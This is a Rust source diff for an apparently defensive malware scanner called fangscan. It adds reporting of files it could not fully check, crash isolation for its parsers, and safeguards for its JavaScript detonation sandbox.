@@ -4,9 +4,12 @@
 
 mod archive;
 mod cab;
+mod contain;
 mod decrypt;
 mod disc;
 mod disk;
+#[cfg(test)]
+mod fuzz;
 mod json;
 mod local;
 mod office;
@@ -253,6 +256,7 @@ const TRAITS: &[(&str, &str)] = &[
 const STARTS: &str = "starts programs (Node child_process)";
 const ANTI_VM: &str = "looks for VMs, sandboxes or analysis tools";
 const EVASIVE: &str = "[sandbox] evasive: only acts when it thinks it is on a real PC";
+const ESCAPE: &str = "[sandbox] got past the script engine's lockdown; Java's SecurityManager stopped it";
 const SCRIPT_EXTS: &[&str] = &[
     "js", "mjs", "cjs", "jse", "vbs", "vbe", "wsf", "hta", "ps1", "psm1", "bat", "cmd", "html", "htm", "svg",
 ];
@@ -337,6 +341,8 @@ struct Finding {
     touched: Vec<&'static str>,
     /// SHA-256 of the file itself (top-level files only), so it can be looked up on VirusTotal.
     hash: String,
+    /// Why this file, or part of it, was not fully checked. Never empty-and-unflagged means clean: see `Status`.
+    unchecked: Vec<String>,
 }
 
 impl Finding {
@@ -349,6 +355,11 @@ impl Finding {
         for (weight, why, technique) in other.reasons {
             if !self.reasons.iter().any(|r| r.1 == why) {
                 self.add(weight, &why, technique);
+            }
+        }
+        for why in other.unchecked {
+            if !self.unchecked.contains(&why) {
+                self.unchecked.push(why);
             }
         }
         for (all, more) in [(&mut self.evidence, other.evidence), (&mut self.indicators, other.indicators)] {
@@ -375,7 +386,7 @@ impl Finding {
 }
 
 fn usage() -> ! {
-    eprintln!("usage: fangscan [--html report.html] <file-or-folder>...\n       fangscan --quarantine <file>... | --allow <file>... | --restore <id>... | --list-quarantine\nexit code: 0 nothing flagged, 1 something flagged, 2 error");
+    eprintln!("usage: fangscan [--html report.html] <file-or-folder>...\n       fangscan --quarantine <file>... | --allow <file>... | --restore <id>... | --list-quarantine\nexit code: 0 everything checked, nothing flagged; 1 something flagged; 2 error; 3 nothing flagged, but not everything could be checked");
     std::process::exit(2);
 }
 
@@ -458,7 +469,12 @@ fn main() {
     let next = AtomicUsize::new(0);
     let bytes = AtomicU64::new(0);
     let found = Mutex::new(Vec::new());
+    // Files, or parts of them, that could not be fully checked: (where, why). Reported, never counted as clean.
+    let unchecked: Mutex<Vec<(String, String)>> = Mutex::new(Vec::new());
     let workers = thread::available_parallelism().map_or(4, |n| n.get());
+    // A parser that panics is reported as "could not check" for that one file; the default hook would print to the
+    // console the app reads, so it only writes to stderr.
+    std::panic::set_hook(Box::new(|info| eprintln!("internal error: {info}")));
     thread::scope(|s| {
         for _ in 0..workers {
             s.spawn(|| {
@@ -467,16 +483,32 @@ fn main() {
                         // `next` runs past the end by one per worker.
                         println!("@{}/{} {}", next.load(Relaxed).min(files.len()), files.len(), json_str(&path.file_name().unwrap_or_default().to_string_lossy()));
                     }
-                    let mut hits: Vec<Finding> = scan_file(path, sandbox, &bytes).into_iter().collect();
-                    if is_archive(&path.to_string_lossy()) || is_document(&path.to_string_lossy()) {
-                        for more in scan_zip(path, sandbox, &bytes) {
-                            // What its name and its contents say about a file belongs together.
-                            match hits.iter_mut().find(|f| f.path == more.path && f.inside == more.inside) {
-                                Some(f) => f.merge(more),
-                                None => hits.push(more),
+                    // One crafted file must not end the whole scan. This is no substitute for running the parsers in a
+                    // process of their own (see docs/THREAT-MODEL.md), but it turns a panic into a report.
+                    let checked = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| {
+                        let mut hits: Vec<Finding> = scan_file(path, sandbox, &bytes).into_iter().collect();
+                        if is_archive(&path.to_string_lossy()) || is_document(&path.to_string_lossy()) {
+                            for more in scan_zip(path, sandbox, &bytes) {
+                                // What its name and its contents say about a file belongs together.
+                                match hits.iter_mut().find(|f| f.path == more.path && f.inside == more.inside) {
+                                    Some(f) => f.merge(more),
+                                    None => hits.push(more),
+                                }
                             }
                         }
+                        hits
+                    }));
+                    let mut hits = checked.unwrap_or_else(|_| {
+                        let mut f = Finding { path: path.clone(), ..Finding::default() };
+                        f.unchecked.push("internal error while reading it (a parser failed); nothing about it is known".into());
+                        vec![f]
+                    });
+                    let notes: Vec<(String, String)> = hits.iter().flat_map(|f| f.unchecked.iter().map(|why| (f.place(), why.clone()))).collect();
+                    if live {
+                        // Path and why, split by a character no Windows path can contain.
+                        notes.iter().for_each(|(at, why)| println!("?{at}|{why}"));
                     }
+                    lock(&unchecked).extend(notes);
                     hits.retain(|f| f.score >= SUSPICIOUS);
                     // The list of known malware is stronger than the list of allowed files.
                     if !hits.is_empty() && !hits.iter().any(|f| f.reasons.iter().any(|r| r.1 == KNOWN)) && local::lists().allows(&hits[0].path) {
@@ -493,13 +525,16 @@ fn main() {
                         // Path, score and details, split by characters no Windows path can contain.
                         hits.iter().for_each(|f| println!("!{}|{}|{}", f.path.display(), f.score, finding_json(f)));
                     }
-                    found.lock().unwrap().extend(hits);
+                    lock(&found).extend(hits);
                 }
             });
         }
     });
 
-    let mut found = found.into_inner().unwrap();
+    let mut found = found.into_inner().unwrap_or_else(|e| e.into_inner());
+    let mut unchecked = unchecked.into_inner().unwrap_or_else(|e| e.into_inner());
+    unchecked.sort();
+    unchecked.dedup();
     found.sort_by(|a, b| b.score.cmp(&a.score));
     for f in found.iter().filter(|_| !live) {
         let verdict = if f.score >= MALWARE { "LIKELY MALWARE" } else { "SUSPICIOUS" };
@@ -522,26 +557,50 @@ fn main() {
             }
         }
     }
+    if !live && !unchecked.is_empty() {
+        println!("\nNOT FULLY CHECKED ({}): these are not known to be clean", unchecked.len());
+        for (at, why) in unchecked.iter().take(200) {
+            println!("    {at}\n      - {why}");
+        }
+    }
     let malware = found.iter().filter(|f| f.score >= MALWARE).count();
     let (bytes, elapsed) = (bytes.load(Relaxed), start.elapsed());
     println!(
-        "\n{} files, {:.1} MB in {:.2?}: {} likely malware, {} suspicious",
+        "\n{} files, {:.1} MB in {:.2?}: {} likely malware, {} suspicious, {} not fully checked",
         files.len(),
         bytes as f64 / 1e6,
         elapsed,
         malware,
-        found.len() - malware
+        found.len() - malware,
+        unchecked.iter().map(|u| &u.0).collect::<BTreeSet<_>>().len(),
     );
+    if SANDBOX_RUNS.load(Relaxed) > 0 {
+        println!("JavaScript sandbox: {} runs, at most {} MB of memory in one", SANDBOX_RUNS.load(Relaxed), SANDBOX_PEAK.load(Relaxed) >> 20);
+    }
     if let Some(out) = html {
-        if let Err(e) = fs::write(&out, dashboard(&roots, files.len(), bytes, elapsed, &found)) {
+        if let Err(e) = fs::write(&out, dashboard(&roots, files.len(), bytes, elapsed, &found, &unchecked)) {
             eprintln!("can't write {}: {e}", out.display());
             std::process::exit(2);
         }
         println!("dashboard: {}", out.display());
     }
-    // Exit codes, as virus scanners use them: 0 nothing flagged, 1 something flagged, 2 error.
     let _ = std::io::stdout().flush();
-    std::process::exit(if found.is_empty() { 0 } else { 1 });
+    std::process::exit(exit_code(!found.is_empty(), !unchecked.is_empty()));
+}
+
+/// Exit codes, as virus scanners use them: 0 everything checked and nothing flagged, 1 something flagged, 2 error,
+/// 3 nothing flagged but some files could not be fully checked (so "clean" can't be said).
+fn exit_code(flagged: bool, unchecked: bool) -> i32 {
+    match (flagged, unchecked) {
+        (true, _) => 1,
+        (false, true) => 3,
+        (false, false) => 0,
+    }
+}
+
+/// A lock that a panic elsewhere can't turn into a second panic: the data behind it is plain lists, still usable.
+fn lock<T>(m: &Mutex<T>) -> std::sync::MutexGuard<'_, T> {
+    m.lock().unwrap_or_else(|e| e.into_inner())
 }
 
 fn techniques_json() -> String {
@@ -551,7 +610,7 @@ fn techniques_json() -> String {
 fn finding_json(f: &Finding) -> String {
     let list = |items: Vec<String>| format!("[{}]", items.join(","));
     format!(
-        r#"{{"path":{},"inside":{},"score":{},"reasons":{},"evidence":{},"chain":{},"triggers":{},"techniques":{},"indicators":{},"network":{},"touched":{},"hash":{}}}"#,
+        r#"{{"path":{},"inside":{},"score":{},"reasons":{},"evidence":{},"chain":{},"triggers":{},"techniques":{},"indicators":{},"network":{},"touched":{},"hash":{},"unchecked":{}}}"#,
         json_str(&f.path.display().to_string()),
         json_str(&f.inside),
         f.score,
@@ -564,6 +623,7 @@ fn finding_json(f: &Finding) -> String {
         list(f.network.iter().map(|n| json_str(n)).collect()),
         list(f.touched.iter().map(|t| json_str(t)).collect()),
         json_str(&f.hash),
+        list(f.unchecked.iter().map(|u| json_str(u)).collect()),
     )
 }
 
@@ -574,7 +634,7 @@ fn template() -> &'static str {
 }
 
 /// The HTML dashboard with this scan's results embedded as JSON.
-fn dashboard(roots: &[PathBuf], files: usize, bytes: u64, elapsed: Duration, found: &[Finding]) -> String {
+fn dashboard(roots: &[PathBuf], files: usize, bytes: u64, elapsed: Duration, found: &[Finding], unchecked: &[(String, String)]) -> String {
     let list = |items: Vec<String>| format!("[{}]", items.join(","));
     let findings = found
         .iter()
@@ -582,12 +642,13 @@ fn dashboard(roots: &[PathBuf], files: usize, bytes: u64, elapsed: Duration, fou
         .collect();
     let generated = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map_or(0, |d| d.as_secs());
     let data = format!(
-        r#"{{"roots":{},"files":{files},"bytes":{bytes},"seconds":{:.2},"generated":{generated},"malware":{MALWARE},"evasive":{},"techniques":{{{}}},"findings":{}}}"#,
+        r#"{{"roots":{},"files":{files},"bytes":{bytes},"seconds":{:.2},"generated":{generated},"malware":{MALWARE},"evasive":{},"techniques":{{{}}},"findings":{},"unchecked":{}}}"#,
         list(roots.iter().map(|r| json_str(&r.display().to_string())).collect()),
         elapsed.as_secs_f64(),
         json_str(EVASIVE),
         techniques_json(),
         list(findings),
+        list(unchecked.iter().map(|(at, why)| format!("[{},{}]", json_str(at), json_str(why))).collect()),
     );
     template().replacen("__FANGSCAN_DATA__", &data, 1)
 }
@@ -645,7 +706,7 @@ fn scan_zip(path: &Path, sandbox: bool, bytes: &AtomicU64) -> Vec<Finding> {
     // A split archive is checked once, whichever of its parts comes first.
     let parts = archive::parts(path);
     static DONE: Mutex<BTreeSet<PathBuf>> = Mutex::new(BTreeSet::new());
-    if parts.len() > 1 && !DONE.lock().unwrap().insert(parts[0].clone()) {
+    if parts.len() > 1 && !lock(&DONE).insert(parts[0].clone()) {
         return Vec::new();
     }
     // People know a split ZIP by its last part, and the others by their first.
@@ -659,15 +720,25 @@ fn scan_zip(path: &Path, sandbox: bool, bytes: &AtomicU64) -> Vec<Finding> {
     }
     let mut z = Unzip { dir, max_depth, too_deep: false, files: 0, budget: MAX_UNPACKED, passwords: passwords(), tries: 2000, sandbox, bytes, found: Vec::new() };
     if fs::create_dir(&z.dir).is_err() {
-        return Vec::new();
+        let mut f = Finding::default();
+        f.unchecked.push("could not make a temporary folder to look inside it".into());
+        return vec![f];
     }
+    // Removed even when a parser panics: the copies in it can be malware.
+    let _gone = TempDir(z.dir.clone());
     z.scan(&parts, &path.file_name().unwrap_or_default().to_string_lossy(), "", 1);
-    let _ = fs::remove_dir_all(&z.dir);
+    if z.budget == 0 {
+        let mut f = Finding::default();
+        f.unchecked.push(format!("only partly checked: more than {} MB would have to be unpacked", MAX_UNPACKED >> 20));
+        z.found.push(f);
+    }
     for f in &mut z.found {
         f.path = path.to_path_buf();
     }
     z.found.sort_by(|a, b| b.score.cmp(&a.score));
-    z.found.truncate(50);
+    // Notes about what could not be checked are kept whatever their score.
+    let mut kept = 0;
+    z.found.retain(|f| { kept += 1; kept <= 50 || !f.unchecked.is_empty() });
     z.found
 }
 
@@ -722,12 +793,14 @@ impl Unzip<'_> {
 
     /// `name` is what the archive in `parts` is called.
     fn scan(&mut self, parts: &[PathBuf], name: &str, prefix: &str, depth: usize) {
-        let Some(mut file) = archive::Source::open(parts) else { return };
+        let Some(mut file) = archive::Source::open(parts) else {
+            return self.broken(prefix, "could not be opened");
+        };
         add_passwords(&mut self.passwords, name);
         let mut all = Contents { prefix, depth, ..Contents::default() };
         if is_document(name) {
             self.document(&mut file, &parts[0], name, &mut all);
-            self.found.extend(all.hits.into_iter().map(|h| h.0).filter(|f| f.score >= SUSPICIOUS));
+            self.found.extend(all.hits.into_iter().map(|h| h.0).filter(|f| f.score >= SUSPICIOUS || !f.unchecked.is_empty()));
             return self.next(all.archives, prefix, depth);
         }
         match archive::kind(&mut file) {
@@ -745,11 +818,14 @@ impl Unzip<'_> {
                 self.disc(&mut file, files, &mut all);
             }
         }
+        if all.broken {
+            self.broken(prefix, "is damaged or of a kind fangscan can't read");
+        }
         for (mut f, script) in all.hits {
             if all.files == 1 && script {
                 f.add(2, "the only file in its archive, a common mail trick", "");
             }
-            self.found.extend(Some(f).filter(|f| f.score >= SUSPICIOUS));
+            self.found.extend(Some(f).filter(|f| f.score >= SUSPICIOUS || !f.unchecked.is_empty()));
         }
         for (reason, mut names) in [("locked with a password, with a program or script inside", all.locked), ("can't be unpacked to check, with a program or script inside", all.unread)] {
             let technique = if reason.starts_with("locked") { "T1027.013" } else { "" };
@@ -867,7 +943,7 @@ impl Unzip<'_> {
     }
 
     fn cab(&mut self, file: &mut archive::Source, all: &mut Contents) {
-        let Some((files, folders)) = cab::read(file) else { return };
+        let Some((files, folders)) = cab::read(file) else { return all.broken = true };
         all.files = files.len();
         for (i, folder) in folders.iter().enumerate() {
             let items: Vec<_> = files.iter().filter(|f| f.place.is_some_and(|p| p.0 == i)).collect();
@@ -887,7 +963,7 @@ impl Unzip<'_> {
     }
 
     fn zip(&mut self, file: &mut archive::Source, all: &mut Contents) {
-        let mut entries = archive::entries(file).unwrap_or_default();
+        let Some(mut entries) = archive::entries(file) else { return all.broken = true };
         entries.retain(|e| !e.name.ends_with('\\'));
         for entry in entries.iter().filter(|e| e.name.to_ascii_lowercase().ends_with(".txt")).take(20) {
             let note = archive::read(file, entry, HEADER as usize).unwrap_or_default();
@@ -927,7 +1003,7 @@ impl Unzip<'_> {
 
     /// The files of a disc or disk image. `unsure`: there may be others.
     fn disc(&mut self, file: &mut archive::Source, files: Option<(Vec<disc::File>, bool)>, all: &mut Contents) {
-        let Some((files, unsure)) = files else { return };
+        let Some((files, unsure)) = files else { return all.broken = true };
         if unsure {
             all.unread.push("Windows may show other files than fangscan can read".into());
         }
@@ -970,7 +1046,7 @@ impl Unzip<'_> {
         let list = match list {
             Ok(list) => list,
             Err(archive::Fault::Locked) => return all.locked.push(HIDDEN_NAMES.into()),
-            Err(archive::Fault::Broken) => return,
+            Err(archive::Fault::Broken) => return all.broken = true,
         };
         all.files = list.items.len();
         // Unpacking needs all of it in memory at once, so big ones take turns.
@@ -979,7 +1055,7 @@ impl Unzip<'_> {
             let items: Vec<_> = list.items.iter().filter(|item| item.place.is_some_and(|p| p.0 == i)).collect();
             items.iter().for_each(|item| all.inflated(&item.name, item.size, list.packed(i)));
             let max = self.budget.min(MAX_FOLDER);
-            let _turn = (folder.size > 32 << 20).then(|| BIG.lock().unwrap());
+            let _turn = (folder.size > 32 << 20).then(|| lock(&BIG));
             let mut data = if folder.size > max { Err(archive::Fault::Broken) } else { list.unpack(file, i, None, max) };
             if matches!(data, Err(archive::Fault::Locked)) {
                 data = self.try_passwords(|p| list.unpack(file, i, Some(p), max).ok()).ok_or(archive::Fault::Locked);
@@ -1014,7 +1090,7 @@ impl Unzip<'_> {
         let list = match list {
             Ok(list) => list,
             Err(archive::Fault::Locked) => return all.locked.push(HIDDEN_NAMES.into()),
-            Err(archive::Fault::Broken) => return,
+            Err(archive::Fault::Broken) => return all.broken = true,
         };
         all.files = list.items.len();
         list.items.iter().filter(|i| i.size < u64::MAX).for_each(|i| all.inflated(&i.name, i.size, i.packed()));
@@ -1057,6 +1133,13 @@ impl Unzip<'_> {
         }
     }
 
+    /// An archive or document whose own structure could not be read: nothing in it was checked.
+    fn broken(&mut self, prefix: &str, how: &str) {
+        let mut f = Finding { inside: prefix.trim_end_matches(" > ").to_string(), ..Finding::default() };
+        f.unchecked.push(format!("its contents were not checked: it {how}"));
+        self.found.push(f);
+    }
+
     /// Text next to a locked file often says what the password is.
     fn note(&mut self, name: &str, text: &[u8]) {
         add_passwords(&mut self.passwords, name);
@@ -1088,7 +1171,7 @@ impl Unzip<'_> {
         }
         self.files += 1;
         let copy = self.dir.join(self.files.to_string());
-        if let Some(mut f) = scan_as(&copy, Some(data), &is.name, self.sandbox, self.bytes).filter(|f| f.score > 0) {
+        if let Some(mut f) = scan_as(&copy, Some(data), &is.name, self.sandbox, self.bytes).filter(|f| f.score > 0 || !f.unchecked.is_empty()) {
             f.inside = format!("{}{full_name}", all.prefix);
             if guessed {
                 f.add(2, "locked to keep scanners out, with a password that is easy to find", "T1027");
@@ -1125,6 +1208,8 @@ struct Contents<'a> {
     hits: Vec<(Finding, bool)>,
     locked: Vec<String>,
     unread: Vec<String>,
+    /// Its own structure could not be read, so nothing in it was checked.
+    broken: bool,
     /// Archives in it, to open next: (copy, name).
     archives: Vec<(PathBuf, String)>,
 }
@@ -1189,7 +1274,8 @@ fn is_infected(e: &std::io::Error) -> bool {
 
 const DISGUISED: &str = "[decoded] disguises what it does";
 const KNOWN: &str = "on your list of known malware";
-const BLOCKED: &str = "blocked by your antivirus as malware";
+/// Not fangscan's own finding: Windows refused to read or keep the file because the antivirus objected.
+const BLOCKED: &str = "[antivirus] your antivirus (not fangscan) blocked this file as malware";
 
 fn scan_file(path: &Path, sandbox: bool, bytes: &AtomicU64) -> Option<Finding> {
     scan_as(path, None, &path.file_name()?.to_string_lossy(), sandbox, bytes)
@@ -1210,8 +1296,13 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
     if let Some(d) = data {
         buf.extend_from_slice(&d[..d.len().min(limit as usize)]);
     } else if let Err(e) = fs::File::open(path).and_then(|f| f.take(limit).read_to_end(&mut buf)) {
-        f.add(5, BLOCKED, "");
-        return is_infected(&e).then_some(f);
+        // Its name can still be judged, which needs no contents.
+        buf.clear();
+        if is_infected(&e) {
+            f.add(5, BLOCKED, "");
+        } else {
+            f.unchecked.push(format!("could not be read: {e}"));
+        }
     }
     // Writes `data` out. False if the antivirus objected, or took the file away right after.
     let allowed = || match data.map(|d| fs::write(path, d)) {
@@ -1220,6 +1311,10 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
         Some(Err(e)) => !is_infected(&e),
     };
     bytes.fetch_add(buf.len() as u64, Relaxed);
+    let size = data.map_or_else(|| fs::metadata(path).map_or(0, |m| m.len()), |d| d.len() as u64);
+    if limit == MAX_READ && size > MAX_READ {
+        f.unchecked.push(format!("only partly checked: scripts are read up to {} MB", MAX_READ >> 20));
+    }
 
     let web = WEB_EXTS.contains(&ext);
     // JavaScript the sandbox can judge by what it does.
@@ -1242,17 +1337,21 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
     if known_bad(path, data, ext, is_program(&buf)) {
         add(&mut f, 10, KNOWN.into(), "");
     }
-    // Whatever it is called: malware drops programs as .dat or .tmp too.
-    if is_program(&buf) && !allowed() {
+    // Whatever it is called: malware drops programs as .dat or .tmp too. One from an archive is only written to disk
+    // when Windows has a signature to verify on it.
+    let program = is_program(&buf);
+    let in_memory = if program { data.and_then(program::examine_unsigned) } else { None };
+    if program && in_memory.is_none() && !allowed() {
         add(&mut f, 5, BLOCKED.into(), "");
-    } else if is_program(&buf) {
-        let seen = program::examine(path);
+    } else if program {
+        let seen = in_memory.unwrap_or_else(|| program::examine(path));
         bytes.fetch_add(seen.read, Relaxed);
         for (weight, why, technique) in seen.reasons {
             add(&mut f, weight, why, technique);
         }
         seen.texts.iter().for_each(|text| indicators(text, &mut f.indicators));
         f.evidence = seen.evidence;
+        f.unchecked.extend(seen.unchecked);
     }
     if name.contains('\u{202e}') {
         add(&mut f, 5, "right-to-left override character hides the real extension".into(), "T1036.002");
@@ -1369,7 +1468,7 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
             let runs = detonate(path, file_name, "pc").and_then(|mut trace| {
                 // Modern JavaScript: rewrite it once in the kind the sandbox engine reads, and run that instead.
                 if trace.contains("\nunreadable: ") && text.len() <= MAX_CONVERT && (clear || !BIG_SCAN.load(Relaxed)) {
-                    converted = Scratch::new(&detonate(path, file_name, "convert")?);
+                    converted = detonate(path, file_name, "convert").ok().and_then(|code| Scratch::new(&code));
                     if let Some(copy) = &converted {
                         trace = detonate(&copy.0, file_name, "pc")?;
                     }
@@ -1386,8 +1485,26 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                     let path = converted.as_ref().map_or(path, |copy| &copy.0);
                     if pc.unreadable {
                         add(&mut f, 0, "[sandbox] could not run it: newer or broken JavaScript".into(), "");
+                        f.unchecked.push("JavaScript the sandbox could not run (newer or broken syntax): static checks only".into());
                     }
-                    judged = !pc.unreadable;
+                    if let Some(why) = &pc.unavailable {
+                        add(&mut f, 0, format!("[sandbox] not run: {why}"), "");
+                        f.unchecked.push(format!("JavaScript sandbox unavailable: {why}"));
+                    }
+                    for run in [&pc, &vm] {
+                        if run.timed_out {
+                            f.unchecked.push("the JavaScript sandbox timed out (20 s), so its behaviour was only partly seen".into());
+                        }
+                    }
+                    if pc.probed_java || vm.probed_java {
+                        add(&mut f, 0, "[sandbox] reached for Java, which the sandbox does not have (blocked)".into(), "");
+                    }
+                    if pc.refused || vm.refused {
+                        // Getting past Rhino's own lockdown is no accident: that is an attack on the sandbox.
+                        add(&mut f, 5, ESCAPE.into(), "");
+                    }
+                    f.unchecked.dedup();
+                    judged = !pc.unreadable && pc.unavailable.is_none();
                     f.network = pc.network.clone();
                     f.touched = pc.touched.clone();
                     for (rule, _, _) in vm.hits.iter().chain(&pc.hits) {
@@ -1408,11 +1525,15 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                             }
                         }
                         f.evidence.splice(0..0, lines.iter().map(|line| format!("real PC only: {line}")));
-                        f.triggers = find_triggers(path, file_name, &hidden);
+                        // Eleven more JVMs per file: in a scan of thousands of files, that is left for a scan of the file itself.
+                        f.triggers = if BIG_SCAN.load(Relaxed) { vec!["not looked for in a scan this big; scan the file alone to see"] } else { find_triggers(path, file_name, &hidden) };
                     }
                     f.chain = pc.chain();
                 }
-                Err(e) => add(&mut f, 0, format!("[sandbox] {e}"), ""),
+                Err(e) => {
+                    add(&mut f, 0, format!("[sandbox] {e}"), "");
+                    f.unchecked.push(format!("JavaScript sandbox failed: {e}"));
+                }
             }
             // Nobody saw what it does. In a big app the words mean nothing, in a small script they deserve a look.
             if !judged && strong && text.len() <= SMALL {
@@ -1421,11 +1542,12 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
         }
     }
 
-    // Whoever signed a script can be held to account for it, as with programs. Its name is still judged.
+    // Whoever signed a script can be held to account for it, as with programs: weak signs don't count, strong ones in
+    // full, and every finding stays in the report. Its name is judged as before.
     if let Some(base) = scripted.filter(|&b| f.reasons[b..].iter().map(|r| r.0).sum::<u32>() > 0) {
-        if f.reasons.iter().map(|r| r.0).sum::<u32>() >= SUSPICIOUS && allowed() && program::signed_script(path, &buf) {
-            f.reasons.truncate(base);
-            (f.evidence, f.chain, f.triggers) = Default::default();
+        if f.reasons.iter().map(|r| r.0).sum::<u32>() >= SUSPICIOUS && allowed() && program::script_signature(path, &buf).trusted() {
+            program::discount(&mut f.reasons[base..]);
+            f.reasons.push((0, "signed by a publisher Windows trusts (checked offline)".into(), ""));
         }
     }
 
@@ -1459,15 +1581,29 @@ struct Run {
     network: Vec<String>,
     touched: Vec<&'static str>,
     unreadable: bool,
+    /// JsBox refused to run the sample: why.
+    unavailable: Option<String>,
+    timed_out: bool,
+    /// The script asked for Rhino's Java globals, which the sandbox hides.
+    probed_java: bool,
+    /// Java's SecurityManager stopped something, so the script got past Rhino's lockdown.
+    refused: bool,
 }
 
 impl Run {
+    /// Reads JsBox's trace. The format, line by line, is documented in docs/ARCHITECTURE.md.
     fn read(trace: &str) -> Run {
         let mut run = Run::default();
         for line in trace.lines() {
             let low = line.to_ascii_lowercase(); // same byte offsets as `line`
             let code = ["eval:", "new function:", "atob:"].iter().any(|p| low.starts_with(p));
             run.unreadable |= line.starts_with("unreadable: ");
+            if let Some(why) = line.strip_prefix("unavailable: ") {
+                run.unavailable = Some(why.to_string());
+            }
+            run.timed_out |= line == TIMED_OUT;
+            run.probed_java |= line.starts_with("blocked: Java access");
+            run.refused |= line.starts_with("blocked: security-manager");
             let real = ["call ", "new ", "set "].iter().any(|p| low.starts_with(p));
             for (pattern, what) in TOUCHES {
                 if !code && low.contains(pattern) && !run.touched.contains(what) {
@@ -1570,12 +1706,21 @@ impl Drop for Scratch {
     }
 }
 
+/// A temporary folder that is removed with everything in it once it is no longer needed, also after a panic.
+struct TempDir(PathBuf);
+
+impl Drop for TempDir {
+    fn drop(&mut self) {
+        let _ = fs::remove_dir_all(&self.0);
+    }
+}
+
 /// Switches on one sandbox giveaway at a time: if the hidden behaviour stops, that is what the script checks for.
 fn find_triggers(path: &Path, file_name: &str, hidden: &[(&'static str, &str)]) -> Vec<&'static str> {
     // At once, each run in its own JVM: one that hangs or crashes can't touch the others.
     let runs: Vec<_> = thread::scope(|s| {
         let threads: Vec<_> = TRAITS.iter().map(|(t, _)| s.spawn(move || detonate(path, file_name, &format!("pc+{t}")))).collect();
-        threads.into_iter().map(|t| t.join().unwrap()).collect()
+        threads.into_iter().map(|t| t.join().unwrap_or_else(|_| Err("sandbox run failed".into()))).collect()
     });
     let stops = |trace: &String| {
         let run = Run::read(trace);
@@ -1627,6 +1772,20 @@ struct Sandbox {
 
 /// The packaged app keeps Java and the jars beside the scanner (scanner\..\runtime, scanner\..\app);
 /// a dev build uses the system Java and javac's output from build.rs.
+/// A build from source uses the Java on PATH and the files cargo built. Only in debug builds: a release must not embed
+/// the build folder, nor run whatever Java or class files sit at that path on another PC.
+#[cfg(debug_assertions)]
+fn dev_sandbox() -> Option<(PathBuf, Vec<PathBuf>)> {
+    let out = PathBuf::from(env!("OUT_DIR"));
+    let parts = vec![out.clone(), Path::new(env!("CARGO_MANIFEST_DIR")).join("jsbox").join("rhino.jar")];
+    out.join("JsBox.class").exists().then(|| (PathBuf::from("java"), parts))
+}
+
+#[cfg(not(debug_assertions))]
+fn dev_sandbox() -> Option<(PathBuf, Vec<PathBuf>)> {
+    None
+}
+
 fn sandbox() -> Option<&'static Sandbox> {
     static SANDBOX: OnceLock<Option<Sandbox>> = OnceLock::new();
     SANDBOX
@@ -1636,14 +1795,9 @@ fn sandbox() -> Option<&'static Sandbox> {
                 let java = a.join("runtime").join("bin").join("java.exe");
                 (java, vec![a.join("app").join("jsbox.jar"), a.join("app").join("rhino.jar")])
             });
-            let dev = (
-                PathBuf::from("java"),
-                vec![PathBuf::from(env!("OUT_DIR")), Path::new(env!("CARGO_MANIFEST_DIR")).join("jsbox").join("rhino.jar")],
-            );
             let (java, parts) = match packaged {
                 Some(p) if p.0.exists() && p.1.iter().all(|f| f.exists()) => p,
-                _ if dev.1[0].join("JsBox.class").exists() => dev,
-                _ => return None,
+                _ => dev_sandbox()?,
             };
             let converter = parts[1].with_file_name("typescript.js");
             Some(Sandbox { java, classpath: env::join_paths(parts).ok()?, converter })
@@ -1657,12 +1811,12 @@ fn slot() -> impl Drop {
     struct Slot;
     impl Drop for Slot {
         fn drop(&mut self) {
-            *RUNNING.0.lock().unwrap() -= 1;
+            *lock(&RUNNING.0) -= 1;
             RUNNING.1.notify_one();
         }
     }
     let max = thread::available_parallelism().map_or(2, |n| (n.get() / 2).max(2));
-    *RUNNING.1.wait_while(RUNNING.0.lock().unwrap(), |n| *n >= max).unwrap() += 1;
+    *RUNNING.1.wait_while(lock(&RUNNING.0), |n| *n >= max).unwrap_or_else(|e| e.into_inner()) += 1;
     Slot
 }
 
@@ -1671,8 +1825,10 @@ fn slot() -> impl Drop {
 fn detonate(path: &Path, file_name: &str, profile: &str) -> Result<String, String> {
     let sandbox = sandbox().ok_or("JS sandbox not found")?;
     let _slot = slot();
-    let mut child = Command::new(&sandbox.java)
-        .args(["-Xmx256m", "-XX:+UseSerialGC", "-XX:TieredStopAtLevel=1", "-cp"])
+    let mut command = Command::new(&sandbox.java);
+    command
+        // -XX:-UsePerfData: no hsperfdata file in %TEMP%. java.security.manager=allow: Java 18-23 accept one too.
+        .args(["-Xmx256m", "-Xss4m", "-XX:+UseSerialGC", "-XX:TieredStopAtLevel=1", "-XX:-UsePerfData", "-Djava.security.manager=allow", "-cp"])
         .arg(&sandbox.classpath)
         .arg("JsBox")
         .arg(path)
@@ -1681,14 +1837,14 @@ fn detonate(path: &Path, file_name: &str, profile: &str) -> Result<String, Strin
         .arg(&sandbox.converter)
         .stdin(Stdio::piped())
         .stdout(Stdio::piped())
-        .stderr(Stdio::null())
-        .spawn()
-        .map_err(|e| format!("can't start java: {e}"))?;
+        .stderr(Stdio::null());
+    let mut contained = contain::spawn(&mut command, contain::MEMORY_LIMIT).map_err(|e| format!("can't start java: {e}"))?;
+    let child = &mut contained.child;
     // The rule patterns: lines matching one are never dropped or cut from the trace, however much noise surrounds them.
     let kept = rules().iter().map(|r| r.0).chain(NETWORK.iter().copied()).chain(TOUCHES.iter().map(|t| t.0));
     let patterns: String = kept.map(|p| format!("{p}\n")).collect();
-    let _ = child.stdin.take().unwrap().write_all(patterns.as_bytes());
-    let mut stdout = child.stdout.take().unwrap();
+    let _ = child.stdin.take().ok_or("no pipe to java")?.write_all(patterns.as_bytes());
+    let mut stdout = child.stdout.take().ok_or("no pipe from java")?;
     // Read on another thread so a chatty script can't fill the pipe and stall until the timeout.
     let reader = thread::spawn(move || {
         let mut out = Vec::new();
